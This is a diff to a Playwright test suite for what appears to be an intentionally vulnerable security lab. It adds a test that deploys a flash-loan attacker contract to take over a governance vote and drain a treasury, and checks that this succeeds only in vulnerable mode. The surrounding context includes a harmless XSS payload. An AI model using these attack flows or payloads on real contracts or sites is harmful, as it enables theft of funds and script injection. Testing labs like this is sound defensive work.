@@ -215,6 +215,22 @@ test('liquidacao: preco spot manipulado liquida posicao saudavel, so no modo vul
   await s.dispose();
 });
 
+test('governanca: flash loan de tokens vota e leva o tesouro, so no modo vulneravel', async ({ playwright, baseURL }) => {
+  if (MOCK) return;
+  const t = await chainTools();
+  const s = await newSession(playwright, baseURL);
+  const g = await (await s.post('/api/lab/gov/new', { data: {} })).json(); // governor + tesouro novos por execucao
+  const atk = await t.deployContract(t.wallet, 'GovFlashAttacker', 'GovFlashAttacker', [g.lender, g.gov]);
+  const govAbi = parseAbi(['function propose(address) returns (uint256)']);
+  const id = (await t.pub.simulateContract({ account: t.payer, address: g.gov, abi: govAbi, functionName: 'propose', args: [atk] })).result;
+  await t.pub.waitForTransactionReceipt({ hash: await t.wallet.sendTransaction({ to: g.gov, data: encodeFunctionData({ abi: govAbi, functionName: 'propose', args: [atk] }), gas: 500000n }) });
+  const hash = await t.wallet.sendTransaction({ to: atk, data: encodeFunctionData({ abi: parseAbi(['function attack(uint256,uint256)']), functionName: 'attack', args: [id, t.parseEther('1000')] }), gas: 2_000_000n });
+  await t.pub.waitForTransactionReceipt({ hash });
+  expect(await t.pub.getBalance({ address: atk }) === t.parseEther('2'), 'tesouro tomado').toBe(VULN);
+  expect(await t.pub.getBalance({ address: g.gov }) === 0n, 'governor esvaziado').toBe(VULN);
+  await s.dispose();
+});
+
 test('xss: script injetado no termo da busca', async ({ page }) => {
   // payload inofensivo: so marca window.__xss; nao envia nada para lugar nenhum
   await page.goto(`/search?q=${encodeURIComponent('<img src=x onerror="window.__xss=1">')}`);
